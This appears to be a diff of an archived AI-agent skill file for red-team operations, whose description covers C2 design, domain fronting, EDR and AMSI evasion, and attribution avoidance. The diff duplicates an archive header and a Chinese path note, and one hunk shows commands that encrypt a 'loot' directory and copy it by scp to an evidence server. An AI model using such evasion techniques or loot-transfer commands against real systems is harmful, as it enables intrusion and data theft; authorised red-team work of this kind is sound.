@@ -1,9 +1,14 @@
 <!-- archived from /root/.hermes/skills/security/offensive-advanced-redteam/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/offensive-advanced-redteam/SKILL.md on 2026-10-21 -->
+
 ---
 name: offensive-advanced-redteam
 description: "Comprehensive red team operations methodology covering full engagement lifecycle from planning through reporting. Addresses engagement scoping and rules of engagement negotiation, multi-tier C2 infrastructure design with redirectors and domain fronting, malleable traffic profiles and beacon tradecraft, OPSEC discipline including attribution avoidance and indicator management, EDR and AMSI evasion techniques using direct syscalls and unhooking, data collection with chain-of-custody controls, and structured reporting with purple team debrief workflows. Covers assumed-breach, external-to-internal, insider threat, and hybrid physical-cyber engagement scenarios with MITRE ATT&CK mapping throughout. Targets operators planning or executing adversary simulation engagements against mature defenders."
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-advanced-redteam`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-advanced-redteam/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/offensive-advanced-redteam`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-advanced-redteam/…')`，不要相对 `references/legacy/` 解析。
 
@@ -385,7 +390,7 @@ tar czf - loot/ | gpg --symmetric --cipher-algo AES256 \
   --batch --passphrase-file /path/to/engagement.key > loot.tar.gz.gpg
 
 # Transfer via SCP to your secure evidence server
-scp loot.tar.gz.gpg <EMAIL-REDACTED>:/engagements/2026-CLIENT/
+scp loot.tar.gz.gpg operator@evidence.internal:/engagements/2026-CLIENT/
 
 # Verify integrity
 sha256sum loot.tar.gz.gpg > loot.tar.gz.gpg.sha256
